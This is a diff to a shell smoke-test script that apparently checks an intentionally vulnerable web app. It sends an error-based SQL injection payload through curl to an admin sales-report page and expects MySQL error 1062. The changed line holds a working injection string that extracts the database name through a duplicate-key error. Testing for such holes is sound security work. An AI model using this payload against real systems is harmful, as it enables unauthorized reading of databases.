@@ -167,7 +167,7 @@ if [ -n "${SMOKE_IMAGE:-}" ]; then
     printf '%s' "$false_report" | grep -Fq '0 orders matched'
 
     echo 'Checking Error-based SQL injection in sales report'
-    error_payload="nobody@example.test' OR (SELECT 1 FROM (SELECT COUNT(*), CONCAT((SELECT DATABASE()), FLOOR(RAND(0)*2)) AS duplicate_key FROM information_schema.tables GROUP BY duplicate_key) AS report_error) -- -"
+    error_payload="nobody@example.test' OR (SELECT 1 FROM (SELECT COUNT(*), CONCAT((SELECT DATABASE()), FLOOR(RAND(0)*2)) AS duplicate_key FROM information_schema.tables GROUP BY duplicate_key) AS report_error)) -- -"
     error_report="$(curl --fail --silent --show-error --get --cookie "$COOKIE_JAR" \
         --data-urlencode "email=$error_payload" "$BASE_URL/admin/sales-report.php")"
     printf '%s' "$error_report" | grep -Fq '1062'
